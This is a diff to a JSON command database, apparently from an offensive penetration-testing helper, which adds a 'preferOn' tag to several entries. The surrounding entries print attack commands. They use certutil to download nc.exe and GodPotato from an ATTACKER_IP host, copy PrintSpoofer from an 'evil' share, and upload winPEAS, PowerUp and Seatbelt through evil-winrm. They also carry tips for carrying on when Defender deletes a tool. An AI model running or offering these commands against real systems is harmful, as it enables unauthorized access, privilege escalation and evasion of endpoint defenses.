@@ -17825,7 +17825,12 @@
     ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
-    "callback": true
+    "callback": true,
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe %TEMP%\\nc.exe\"",
@@ -17847,7 +17852,12 @@
     ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
-    "callback": true
+    "callback": true,
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe %TEMP%\\gp.exe\"",
@@ -17869,7 +17879,12 @@
     ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato.",
-    "callback": true
+    "callback": true,
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\PrintSpoofer64.exe %TEMP%\\ps.exe\"",
@@ -18592,7 +18607,12 @@
     ],
     "fallback": true,
     "useWhen": "curl is missing too (older than Windows 10)",
-    "rowKey": "w7"
+    "rowKey": "w7",
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "upload /home/mark/evil/winPEASx64.exe C:/Users/<USER>/AppData/Local/Temp/wp.exe",
@@ -19004,7 +19024,12 @@
      "PowerShell (evil-winrm)"
     ],
     "fallback": true,
-    "useWhen": "curl is missing too"
+    "useWhen": "curl is missing too",
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "upload /home/mark/evil/PowerUp.ps1 C:/Users/<USER>/AppData/Local/Temp/PowerUp.ps1",
@@ -19153,7 +19178,12 @@
      "PowerShell (evil-winrm)"
     ],
     "fallback": true,
-    "useWhen": "curl is missing too (older than Windows 10 1803)"
+    "useWhen": "curl is missing too (older than Windows 10 1803)",
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "upload /home/mark/evil/Seatbelt.exe C:/Users/<USER>/AppData/Local/Temp/sb.exe",
@@ -21813,7 +21843,12 @@
     "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
     "section": "DUMP",
     "route": "A shell on the box",
-    "fallback": true
+    "fallback": true,
+    "preferOn": [
+     "winrm",
+     "revshell",
+     "shell"
+    ]
    },
    {
     "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
